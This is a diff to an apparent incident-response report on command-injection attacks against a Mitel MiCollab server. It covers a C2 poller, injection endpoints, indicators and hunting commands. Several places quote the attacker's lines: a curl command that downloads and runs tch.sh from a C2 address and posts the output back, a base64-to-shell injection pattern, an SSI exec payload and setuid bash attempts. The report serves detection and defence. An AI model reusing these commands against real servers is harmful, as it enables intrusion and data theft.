@@ -105,7 +105,7 @@
 <p>Each run requests a command and posts back whatever it produced:</p>
 <pre><code>GET  http://&lt;c2&gt;/cmd?i=&lt;id&gt;&amp;h=&lt;host&gt;&amp;u=&lt;user&gt;
 POST http://&lt;c2&gt;/out?i=&lt;id&gt;&amp;h=&lt;host&gt;&amp;u=&lt;user&gt;     (output staged in /tmp/.awvo.&lt;pid&gt;)</code></pre>
-<p>The poller used <code>216.203.20.197</code> from 00:32 to 02:15 UTC and <code>168.100.9.153</code> from 06:16 UTC. Tools were fetched from <code>/f/</code> on the C2, and scanners reported in with <code>/beat?h=&lt;ip&gt;</code> (<code>master.sh</code>, <code>s1.sh</code>, <code>s2.sh</code>, <code>scan2.sh</code>, <code>scan3.sh</code>, <code>tch.sh</code>). All traffic was plain HTTP on port 80. Empty polls returned 385 B. The poller is not a resident process, so a process listing between runs shows nothing.</p>
+<p>The poller used <code>216.203.20.197</code> from 00:32 to 02:15 UTC and <code>168.100.9.153</code> from 06:16 UTC. Tools were fetched from <code>/f/</code> on the C2, and scanners reported in with <code>/beat?h=&lt;ip&gt;</code> (<code>master.sh</code>, <code>s1.sh</code>, <code>s2.sh</code>, <code>scan2.sh</code>, <code>scan3.sh</code>, <code>tch.sh</code>). All traffic was plain HTTP on port 80. With no command waiting, the C2 answered a poll with <code>204 No Content</code> and an empty body; the whole session was about 385 B. A second, earlier version of the poller calls <code>/usr/bin/curl</code> by full path and allows 20 seconds for the upload where the later one allows 30; it is the copy <code>.awvm</code> writes, and the YARA rule below matches both. The poller is not a resident process, so a process listing between runs shows nothing.</p>
 </section>
 
 <section id="collection">
@@ -131,7 +131,7 @@ POST http://&lt;c2&gt;/out?i=&lt;id&gt;&amp;h=&lt;host&gt;&amp;u=&lt;user&gt;   
 <section id="upload">
 <h2>Second path: <code>upload_new_docs</code></h2>
 <p>From 09:15 to 11:56 UTC, <code>13.140.168.109</code> and then <code>23.234.72.68</code> ran commands through the file names of documents uploaded to <code>POST /awcuser/cgi-bin/upload_new_docs</code>, after saving a conference as above. Output was written into the AWV slides folder as <code>o&lt;number&gt;.txt</code> and read back with <code>GET /awc/slides/o&lt;number&gt;.txt</code>. The server's error log records the injection as <code>chmod: cannot access '/tmp/ab.jpg'</code> from <code>upload_new_docs</code>.</p>
-<p>This operator wrote two server-side include files (<code>&lt;!--#exec cmd="id;hostname;uname -r;rpm -q awc-oem-Axis2 ..."--&gt;</code>), which most likely executed (a third way to run commands), and tried <code>sudo</code> six times, including copying <code>bash</code> to <code>/tmp/.k0343</code> and <code>/tmp/.k1384</code> to make it setuid. All six were refused. Both sources sent the same full Chrome 124 user agent on Windows, unlike the <code>vcs_call</code> tooling.</p>
+<p>This operator wrote two server-side include files (<code>&lt;!--#exec cmd="id;hostname;uname -r;rpm -q awc-oem-Axis2 ..."--&gt;</code>), which most likely executed (a third way to run commands). The second was requested at 09:21:38 UTC straight after two <code>POST /awcuser/cgi-bin/vcs_conf_schedule</code> requests that returned about 990 B (a normal save returns 49,016 B), with no upload in between. <code>vcs_conf_schedule</code> builds the same <code>chmod 600</code> / <code>%s "%s"</code> shell commands as <code>upload_new_docs</code> and accepts uploaded dial-list files, so we assess it as a further entry point for the same flaw. All 19 schedule requests answered with 987 to 994 B that day came from the two <code>upload_new_docs</code> addresses, from 09:20 to 09:55 UTC. The operator also tried <code>sudo</code> six times, including copying <code>bash</code> to <code>/tmp/.k0343</code> and <code>/tmp/.k1384</code> to make it setuid. All six were refused. Both sources sent the same full Chrome 124 user agent on Windows, unlike the <code>vcs_call</code> tooling.</p>
 </section>
 
 <section id="rivals">
@@ -150,7 +150,7 @@ POST http://&lt;c2&gt;/out?i=&lt;id&gt;&amp;h=&lt;host&gt;&amp;u=&lt;user&gt;   
 <p>The victim rebuilt the server from backups that predate the attack. The first restore received a failed sign-in and a saved conference within an hour of booting. On the second, the actor tried two other entry points, the portal page <code>awvhelp.jsp</code> and NuPoint's DWR recording endpoint, both carrying the same follow-on command (download <code>/f/tch.sh</code> from <code>168.100.9.153</code>, run it, post output to <code>/out</code>):</p>
 <ul>
   <li><code>GET /portal/awvhelp.jsp?c=(curl -s -m 30 -o /tmp/.t.sh 'http://168.100.9.153/f/tch.sh?d='$(date +%s) &amp;&amp; chmod 700 /tmp/.t.sh &amp;&amp; ... )</code>, four times. All returned 404, so no such page existed there.</li>
-  <li><code>POST /npm-pwg/dwr/exec/RecordingUtils.installRecordingFile.dwr</code> with the command base64-encoded in a parameter, ten times from 23:27 to 00:28 UTC. All returned 401 with 372 B.</li>
+  <li><code>POST /npm-pwg/dwr/exec/RecordingUtils.installRecordingFile.dwr</code> with the command base64-encoded in a parameter, ten times from 23:27 to 00:28 UTC. All returned 401 with 372 B. NuPoint's own log, <code>/usr/vm/log/pwg/current</code>, records each one as <code>DwrAuthenticationFilter: Rejected unauthenticated DWR exec request to /npm-pwg/dwr/exec/RecordingUtils.installRecordingFile.dwr</code>. An earlier probe of the same endpoint on 14 November, from another address, is logged as <code>Rejected DWR request with malicious parameters</code>.</li>
 </ul>
 <p>The restored servers saved the actor's conference bookings, and nothing else was found on them.</p>
 </section>
@@ -195,6 +195,8 @@ POST http://&lt;c2&gt;/out?i=&lt;id&gt;&amp;h=&lt;host&gt;&amp;u=&lt;user&gt;   
 <tr><th>Pattern</th><th>Meaning</th></tr>
 <tr><td><code>GET /awcuser/cgi-bin/vcs_call?...legid=$(</code> with <code>base64 -d)|sh</code></td><td>Command injection</td></tr>
 <tr><td><code>POST /awcuser/cgi-bin/vcs_conf_schedule</code> seconds before, often from a different address</td><td>Conference saved for the injection</td></tr>
+<tr><td><code>POST /awcuser/cgi-bin/vcs_conf_schedule</code> answered with about 990 B, followed by a request for a new file in <code>/awc/slides/</code></td><td>Assessed command injection through the dial-list upload</td></tr>
+<tr><td>Inbound HTTP response <code>204 No Content</code> to <code>GET /cmd?i=</code></td><td>Idle C2 answer to a poll</td></tr>
 <tr><td><code>POST /awcuser/cgi-bin/upload_new_docs</code>, then <code>GET /awc/slides/o&lt;n&gt;.txt</code> or <code>k&lt;n&gt;.txt</code></td><td>File-name injection and output read-back</td></tr>
 <tr><td><code>GET /awc/slides/*.shtml</code>, <code>/awc/slides/zzres.txt</code>, <code>/awc/slides/zscan_*.txt</code></td><td>Probe files and outputs in the slides folder</td></tr>
 <tr><td><code>GET /portal/awvhelp.jsp?c=</code></td><td>Command attempt</td></tr>
@@ -207,6 +209,7 @@ POST http://&lt;c2&gt;/out?i=&lt;id&gt;&amp;h=&lt;host&gt;&amp;u=&lt;user&gt;   
 <div class="tbl"><table>
 <tr><th>Indicator</th><th>Meaning</th></tr>
 <tr><td><code>/var/spool/cron/www</code> running <code>.awvc</code></td><td>Persistence</td></tr>
+<tr><td><code>Rejected unauthenticated DWR exec request to /npm-pwg/dwr/exec/RecordingUtils.installRecordingFile.dwr</code> or <code>Rejected DWR request with malicious parameters</code> in <code>/usr/vm/log/pwg/current</code></td><td>Refused recording-endpoint attempt</td></tr>
 <tr><td><code>/tmp/.awvc</code>, <code>/usr/awc/data/.awvc</code>, <code>/var/tmp/.awvc</code></td><td>Poller copies (hash differs per victim)</td></tr>
 <tr><td><code>/tmp/.awvo.*</code>, <code>/tmp/.awvm</code>, <code>/tmp/s1.sh</code>, <code>/tmp/s2.sh</code>, <code>/tmp/.s2.sh</code>, <code>/tmp/s3.sh</code>, <code>/tmp/.ns2.sh</code>, <code>/tmp/.ns3q</code>, <code>/tmp/.f2.sh</code>, <code>/tmp/.t.sh</code></td><td>Scripts and poller output</td></tr>
 <tr><td><code>/tmp/s1_&lt;ip&gt;/</code>, <code>s2_&lt;ip&gt;/</code>, <code>s3_&lt;ip&gt;/</code>, <code>f2_&lt;ip&gt;/</code>, <code>/tmp/.ns3_scan_&lt;ip&gt;.txt</code>, <code>*.run</code></td><td>Staging folders, named after the server's public address</td></tr>
@@ -335,6 +338,14 @@ level: critical</code></pre>
 <pre><code># web logs: injections, uploads, probes
 zgrep -hE 'vcs_call\?.*legid=.*(base64|%24%28)|awvhelp\.jsp\?c=|RecordingUtils\.installRecordingFile|upload_new_docs|/awc/slides/(o[0-9]+|k[0-9]+|zzres|zscan_)' /var/log/httpd/access_log*
 zgrep -h "cannot access '/tmp/ab.jpg'" /var/log/httpd/error_log*
+zgrep -hE 'POST /awcuser/cgi-bin/vcs_conf_schedule [^"]*" 200 (9[0-9]{2}|1[0-9]{3}) ' /var/log/httpd/access_log*
+
+# NuPoint web gateway: refused recording-endpoint attempts (run as root)
+grep -h 'Rejected .*DWR' /usr/vm/log/pwg/current*
+
+# patch check: after awc-audio-newupg 10.3.0.8 these return 0 (run as root)
+for f in /usr/awc/www/cgi-bin/upload_new_docs /usr/awc/www/cgi-bin/vcs_conf_schedule; do strings "$f" | grep -c '^chmod 600 $'; done
+rpm -q awc-audio-newupg
 
 # persistence and tools (run as root)
 crontab -u www -l; ls -la /var/spool/cron/
@@ -352,7 +363,7 @@ zgrep -h 'cn=root' /var/log/slapd*
 
 # network: any host talking to the C2 or published infrastructure
 168.100.9.153  216.203.20.197  204.76.203.204  204.76.203.216</code></pre>
-<p>Upgrading to MiCollab 10.3.0.18 alone does not leave the affected range; the advisory's patch is needed on top. If the server was compromised, assume everything readable by the web server account was taken. That includes the local LDAP admin password, the SIP, PIN and token stores, and the key folders. Restoring from backup brings the same values back.</p>
+<p>Upgrading to MiCollab 10.3.0.18 alone does not leave the affected range; the advisory's patch is needed on top. On one server we examined, the <code>awc-audio-newupg-10.3.0.8</code> package replaced 27 of the 28 AWV programs, and afterwards none of the programs in that folder held the <code>chmod 600</code> or <code>%s "%s"</code> command strings. Mitel has not confirmed that this package is the fix named in the advisory. If the server was compromised, assume everything readable by the web server account was taken. That includes the local LDAP admin password, the SIP, PIN and token stores, and the key folders. Restoring from backup brings the same values back.</p>
 </section>
 
 <section id="attack" class="wide">
